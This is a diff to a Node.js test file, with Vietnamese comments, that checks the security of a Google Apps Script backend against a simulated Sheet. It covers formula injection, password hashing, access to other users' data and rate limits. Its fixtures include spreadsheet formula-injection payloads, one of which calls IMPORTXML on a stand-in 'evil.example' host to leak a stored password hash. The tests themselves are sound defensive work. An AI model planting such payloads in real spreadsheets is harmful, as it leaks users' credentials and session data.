@@ -1,5 +1,14 @@
 /* Kiểm thử backend Code.gs với Google Sheet giả lập (chạy: node tests/gas.test.js) */
 const fs = require('fs'); const vm = require('vm'); const crypto = require('crypto'); const path = require('path');
+// Giả lập cách Google Sheet xử lý chuỗi: '=...' / '+...' / '-...' / '@...' thành CÔNG THỨC; dấu ' đầu = lưu nguyên văn
+const FORMULAS = [];
+function writeCell(x) {
+  if (typeof x === 'string' && x.startsWith("'")) return x.slice(1);
+  if (typeof x === 'string' && /^[=+@]/.test(x) && x.length > 1) { FORMULAS.push(x); return { formula: x }; }
+  if (typeof x === 'string' && /^-[^\d.]/.test(x)) { FORMULAS.push(x); return { formula: x }; }
+  return x;
+}
+function readCell(v) { if (v === undefined) return ''; if (v && v.formula) return '#EVALUATED'; return v; }
 function makeSheet(name) {
   const sh = { name, data: [], maxRows: 1000, maxCols: 26, formats: {} };
   const ensure = (r, c) => { while (sh.data.length < r) sh.data.push([]); sh.data.forEach((row) => { while (row.length < c) row.push(''); }); };
@@ -13,9 +22,9 @@ function makeSheet(name) {
   sh.getRange = (r, c, nr = 1, nc = 1) => {
     if (r + nr - 1 > sh.maxRows) throw new Error('Range ngoài kích thước sheet');
     const rg = {
-      getValues: () => { ensure(r + nr - 1, c + nc - 1); const out = []; for (let i = 0; i < nr; i++) out.push(sh.data[r - 1 + i].slice(c - 1, c - 1 + nc).map((v) => (v === undefined ? '' : v))); return out; },
-      setValues: (v) => { if (v.length !== nr || v[0].length !== nc) throw new Error('Sai kích thước setValues ' + v.length + 'x' + v[0].length + ' vs ' + nr + 'x' + nc); ensure(r + nr - 1, c + nc - 1); v.forEach((row, i) => row.forEach((x, j) => { sh.data[r - 1 + i][c - 1 + j] = x; })); return rg; },
-      setValue: (x) => { ensure(r, c); sh.data[r - 1][c - 1] = x; return rg; },
+      getValues: () => { ensure(r + nr - 1, c + nc - 1); const out = []; for (let i = 0; i < nr; i++) out.push(sh.data[r - 1 + i].slice(c - 1, c - 1 + nc).map(readCell)); return out; },
+      setValues: (v) => { if (v.length !== nr || v[0].length !== nc) throw new Error('Sai kích thước setValues ' + v.length + 'x' + v[0].length + ' vs ' + nr + 'x' + nc); ensure(r + nr - 1, c + nc - 1); v.forEach((row, i) => row.forEach((x, j) => { sh.data[r - 1 + i][c - 1 + j] = writeCell(x); })); return rg; },
+      setValue: (x) => { ensure(r, c); sh.data[r - 1][c - 1] = writeCell(x); return rg; },
       clearContent: () => { ensure(r + nr - 1, c + nc - 1); for (let i = 0; i < nr; i++) for (let j = 0; j < nc; j++) sh.data[r - 1 + i][c - 1 + j] = ''; return rg; },
       setNumberFormat: () => rg, setFontWeight: () => rg, setBackground: () => rg,
     };
@@ -26,7 +35,7 @@ function makeSheet(name) {
 }
 const sheets = {};
 const ss = { getName: () => 'Test DB', getUrl: () => 'x', getSheetByName: (n) => sheets[n] || null, insertSheet: (n) => (sheets[n] = makeSheet(n)) };
-const cache = {}; const triggers = []; const fetched = [];
+const cache = {}; const triggers = []; const fetched = []; const props = {};
 const TYGIA = `<html><head><title>Tỷ giá USD chợ đen hôm nay 27-11-2026</title></head><body><nav>giá usd chợ đen</nav>
 <table><tr><td>Vietcombank</td><td>25,600</td><td>26,010</td></tr></table>
 <h2><a href="/">Gi&aacute; đô la chợ đen</a></h2><table><tr><th></th><th>Mua vào</th><th>Bán ra</th></tr>
@@ -43,14 +52,15 @@ function FIXTURES(url, o) {
 }
 const ctx = {
   SpreadsheetApp: { getActiveSpreadsheet: () => ss, openById: () => ss },
-  PropertiesService: { getScriptProperties: () => ({ getProperty: () => null }) },
+  PropertiesService: { getScriptProperties: () => ({ getProperty: (k) => (k in props ? props[k] : null), setProperty: (k, v) => { props[k] = v; } }) },
   CacheService: { getScriptCache: () => ({ get: (k) => cache[k] || null, put: (k, v) => { cache[k] = v; }, remove: (k) => { delete cache[k]; } }) },
   LockService: { getScriptLock: () => ({ waitLock: () => {}, releaseLock: () => {} }) },
   ContentService: { MimeType: { JSON: 'json' }, createTextOutput: (s) => ({ s, setMimeType() { return this; } }) },
   Utilities: {
     getUuid: () => crypto.randomUUID(),
     DigestAlgorithm: { SHA_256: 'sha256' }, Charset: { UTF_8: 'utf8' },
-    computeDigest: (alg, s) => Array.from(crypto.createHash('sha256').update(s, 'utf8').digest()),
+    computeDigest: (alg, s) => Array.from(crypto.createHash('sha256').update(s, 'utf8').digest()).map((b) => (b > 127 ? b - 256 : b)),
+    computeHmacSha256Signature: (v, k) => Array.from(crypto.createHmac('sha256', k).update(v, 'utf8').digest()).map((b) => (b > 127 ? b - 256 : b)),
     base64Encode: (b) => Buffer.from(b.map((x) => (x + 256) % 256)).toString('base64'),
     formatDate: (d) => d.toISOString().slice(0, 10),
   },
@@ -122,5 +132,76 @@ ok(sheets.MarketHistory.getLastRow() - 1 === 5, 'lịch sử: mỗi mã 1 dòng 
 const ld = call({ action: 'load', token: tb });
 ok(ld.market && ld.market.latest.length === 5 && ld.market.history.length === 5, 'load trả kèm giá thị trường');
 ok(!call({ action: 'refreshMarket' }).ok, 'refreshMarket cần đăng nhập');
+
+// ================================================================ BẢO MẬT
+console.log('--- bảo mật');
+const raw = (n) => JSON.stringify(sheets[n].data);
+const tok2 = call({ action: 'login', email: 'b@x.com', password: 'newpass' }).token;
+const evil = { id: 'evil1', date: '2026-01-01', direction: 'Cash Out', amount: 1, content: '=JOIN(",",Sessions!A:A)', note: '+IMPORTXML("http://evil.example/?"&Users!D2,"//a")', counterparty: '@SUM(1)', item: '-HYPERLINK("x")', group: '\t=1+1' };
+FORMULAS.length = 0;
+call({ action: 'save', token: tok2, table: 'Transactions', rows: [evil] });
+const back = call({ action: 'load', token: tok2 }).tables.Transactions.find((t) => t.id === 'evil1');
+ok(FORMULAS.length === 0, 'chuỗi = + - @ không bao giờ thành công thức trong Sheet (' + FORMULAS.join(' | ') + ')');
+ok(back.content === evil.content && back.note === evil.note && back.counterparty === evil.counterparty && back.item === evil.item, 'đọc lại đúng nguyên văn nội dung người dùng nhập');
+call({ action: 'replace', token: tok2, table: 'Settings', rows: [{ id: 'x', value: '=1+1' }] });
+ok(FORMULAS.length === 0, 'replace cũng chặn công thức');
+delete cache.reg_count;
+const ev = call({ action: 'register', email: 'evil@x.com', password: 'secret9', name: '=Users!D2' });
+ok(ev.ok && FORMULAS.length === 0 && call({ action: 'me', token: ev.token }).user.name === '=Users!D2', 'tên hiển thị dạng công thức được lưu nguyên văn');
+ok(!call({ action: 'register', email: '=x@y.com', password: 'secret9' }).ok, 'email bắt đầu bằng = bị từ chối');
+ok(!raw('Sessions').includes(ev.token) && !raw('Sessions').includes(tok2), 'Sheet Sessions không chứa token gốc (chỉ mã băm)');
+ok(sheets.Users.data.slice(1).filter((r) => r[0]).every((r) => String(r[3]).startsWith('v2$')), 'mật khẩu băm dạng v2 (HMAC + PEPPER)');
+ok(props.PEPPER && !raw('Users').includes(props.PEPPER), 'khoá PEPPER chỉ nằm trong Script Properties');
+// người dùng cũ v1 tự nâng cấp
+const v1salt = 'salt-old'; sheets.Users.getRange(sheets.Users.getLastRow() + 1, 1, 1, 7).setValues([['u_old', 'old@x.com', 'Old', ctx.hash_('oldpass', v1salt), v1salt, '', '']]);
+ok(call({ action: 'login', email: 'old@x.com', password: 'oldpass' }).ok, 'tài khoản mật khẩu cũ (v1) vẫn đăng nhập được');
+ok(String(sheets.Users.data.find((r) => r[0] === 'u_old')[3]).startsWith('v2$') && call({ action: 'login', email: 'old@x.com', password: 'oldpass' }).ok, 'mật khẩu v1 tự nâng cấp lên v2');
+// bảng hệ thống / tên bảng lạ
+['Users', 'Sessions', 'MarketPrices', '__proto__', 'constructor', 'toString'].forEach((t) => {
+  ok(!call({ action: 'save', token: tok2, table: t, rows: [{ id: 'x' }] }).ok && !call({ action: 'replace', token: tok2, table: t, rows: [] }).ok && !call({ action: 'remove', token: tok2, table: t, ids: ['x'] }).ok, 'không ghi được bảng "' + t + '"');
+});
+ok(!call({ action: 'batch', token: tok2, ops: [{ op: 'save', table: 'Users', rows: [{ id: 'x' }] }] }).ok, 'batch không ghi được bảng Users');
+// không sửa được dữ liệu người khác dù trùng id
+const before = JSON.stringify(call({ action: 'load', token: tb }).tables.Transactions);
+call({ action: 'save', token: ev.token, table: 'Transactions', rows: [{ id: 't1', amount: 1 }, { id: 'evil1', amount: 2 }] });
+call({ action: 'remove', token: ev.token, table: 'Transactions', ids: ['t1', 'evil1'] });
+call({ action: 'replace', token: ev.token, table: 'Transactions', rows: [] });
+const after = JSON.stringify(call({ action: 'load', token: tb }).tables.Transactions); if (after !== before) console.log('DIFF', before.length, after.length, before.slice(0,300), '||', after.slice(0,300));
+ok(after === before, 'tài khoản khác không sửa/xoá được dữ liệu của B (trùng id)');
+// giới hạn
+ok(!call({ action: 'batch', token: tok2, ops: Array.from({ length: 41 }, () => ({ op: 'save', table: 'Budget', rows: [] })) }).ok, 'tối đa 40 thao tác / lần');
+ok(!call({ action: 'save', token: tok2, table: 'Budget', rows: Array.from({ length: 5001 }, (_, i) => ({ id: 'b' + i })) }).ok, 'tối đa 5000 dòng / lần');
+ok(!call({ action: 'save', token: tok2, table: 'Budget', rows: [{ id: 'x'.repeat(81) }] }).ok, 'id quá dài bị từ chối');
+call({ action: 'save', token: tok2, table: 'Transactions', rows: [{ id: 'long', content: 'a'.repeat(5000) }] });
+ok(call({ action: 'load', token: tok2 }).tables.Transactions.find((t) => t.id === 'long').content.length === 2000, 'ô chữ cắt còn 2000 ký tự');
+ok(!JSON.parse(ctx.doPost({ postData: { contents: JSON.stringify({ action: 'ping', pad: 'x'.repeat(3000001) }) } }).s).ok, 'yêu cầu > 3MB bị từ chối');
+ok(!call({ action: 'load', token: 'x'.repeat(500) }).ok && !call({ action: 'load', token: { a: 1 } }).ok, 'token sai kiểu / quá dài bị từ chối');
+// khoá API
+props.API_KEY = 'k-123';
+ok(call({ action: 'ping' }).code === 'FORBIDDEN', 'có API_KEY: gọi thẳng Apps Script không kèm khoá bị chặn');
+ok(call({ action: 'ping', _key: 'k-12' }).code === 'FORBIDDEN', 'sai khoá bị chặn');
+ok(call({ action: 'ping', _key: 'k-123' }).ok, 'đúng khoá đi qua');
+delete props.API_KEY;
+// đóng đăng ký
+props.ALLOW_REGISTER = 'false'; delete cache.reg_count;
+ok(!call({ action: 'register', email: 'new1@x.com', password: 'secret9' }).ok, 'ALLOW_REGISTER=false chặn đăng ký mới');
+delete props.ALLOW_REGISTER;
+delete cache.reg_count; let n = 0; for (let i = 0; i < 12; i++) if (call({ action: 'register', email: 'spam' + i + '@x.com', password: 'secret9' }).ok) n++;
+ok(n === 10, 'tối đa 10 đăng ký mới mỗi giờ (' + n + ')');
+// đổi mật khẩu đăng xuất thiết bị khác
+const s1 = call({ action: 'login', email: 'evil@x.com', password: 'secret9' }).token;
+const s2 = call({ action: 'login', email: 'evil@x.com', password: 'secret9' }).token;
+call({ action: 'changePassword', token: s1, oldPassword: 'secret9', newPassword: 'secret10' });
+ok(call({ action: 'load', token: s1 }).ok && !call({ action: 'load', token: s2 }).ok, 'đổi mật khẩu: giữ phiên hiện tại, đăng xuất phiên khác');
+// sai mật khẩu nhiều lần
+for (let i = 0; i < 10; i++) call({ action: 'login', email: 'evil@x.com', password: 'wrong' });
+ok(/quá nhiều/.test(call({ action: 'login', email: 'evil@x.com', password: 'secret10' }).error), 'khoá đăng nhập sau 10 lần sai');
+delete cache['fail_evil@x.com'];
+// xoá tài khoản
+ok(!call({ action: 'deleteAccount', token: s1, password: 'sai' }).ok, 'xoá tài khoản cần đúng mật khẩu');
+ok(call({ action: 'deleteAccount', token: s1, password: 'secret10' }).ok, 'xoá tài khoản');
+ok(!call({ action: 'load', token: s1 }).ok && !call({ action: 'login', email: 'evil@x.com', password: 'secret10' }).ok && !raw('Users').includes('evil@x.com') && !sheets.Transactions.data.some((r) => r[0] === ev.user.user_id), 'tài khoản, phiên và dữ liệu đã bị xoá hết');
+ok(!/Bảng không tồn tại: |Hành động không hỗ trợ: /.test(JSON.stringify(call({ action: 'hack', token: tb }))), 'thông báo lỗi không phản chiếu dữ liệu đầu vào');
+
 console.log(fails ? fails + ' lỗi' : 'Tất cả kiểm thử backend đạt');
 process.exit(fails ? 1 : 0);
